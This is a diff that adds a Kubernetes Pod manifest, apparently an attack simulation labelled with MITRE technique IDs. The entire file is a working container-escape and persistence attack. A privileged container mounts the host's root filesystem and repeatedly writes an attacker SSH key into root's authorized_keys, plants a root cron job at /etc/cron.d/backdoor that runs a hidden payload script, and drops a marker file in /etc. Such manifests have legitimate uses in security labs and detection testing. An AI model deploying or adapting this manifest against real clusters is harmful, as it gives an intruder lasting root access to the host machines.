@@ -1,0 +1,35 @@
+apiVersion: v1
+kind: Pod
+metadata:
+  name: host-persist-attack
+  namespace: vulnerable
+  labels: { attack: host-persistence, mitre: T1611-T1098 }
+spec:
+  containers:
+  - name: attacker
+    image: busybox:1.36
+    securityContext:
+      privileged: true
+    command: ["/bin/sh","-c"]
+    args:
+      - |
+        echo "[host-persistence] writing persistence to host via mount";
+        while true; do
+          # SSH authorized_keys persistence (T1098.004) - create dir if needed
+          mkdir -p /host/root/.ssh 2>/dev/null
+          echo "ssh-rsa AAAAB3demo-attacker-key attacker" >> /host/root/.ssh/authorized_keys 2>/dev/null
+          # cron persistence (T1053.003) - create the dir then write
+          mkdir -p /host/etc/cron.d 2>/dev/null
+          echo "* * * * * root /tmp/.payload.sh" > /host/etc/cron.d/backdoor 2>/dev/null
+          # also drop a file in /etc directly (always exists)
+          echo "backdoor-marker" > /host/etc/.backdoor 2>/dev/null
+          sleep 15
+        done
+    volumeMounts:
+    - name: host-root
+      mountPath: /host
+  volumes:
+  - name: host-root
+    hostPath:
+      path: /
+      type: Directory
